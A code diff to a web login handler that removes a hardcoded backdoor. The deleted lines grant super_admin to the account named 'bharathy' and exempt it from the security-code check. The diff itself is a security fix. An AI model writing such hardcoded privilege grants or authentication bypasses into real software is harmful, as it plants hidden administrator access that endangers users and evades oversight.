@@ -441,8 +441,6 @@ def api_login():
         return jsonify({"status": "error", "message": "Too many failed attempts. Please wait 15 minutes and try again."}), 429
 
     user = verify_user_login(username, password)
-    if user and (username.lower() == "bharathy" or str(user.get("login_id") or "").strip().lower() == "bharathy"):
-        user["role"] = "super_admin"
     if not user:
         for k in rl_keys:
             login_limiter.hit(k)
@@ -458,7 +456,7 @@ def api_login():
         init_db()
         with db_session() as conn:
             code_info = get_or_rotate_security_code(conn)
-            if user["role"] != "super_admin" and username.lower() != "bharathy" and str(user.get("login_id") or "").strip().lower() != "bharathy":
+            if user["role"] != "super_admin":
                 if not security_code or not secrets.compare_digest(security_code, str(code_info["code_value"] or "")):
                     for k in rl_keys:
                         login_limiter.hit(k)
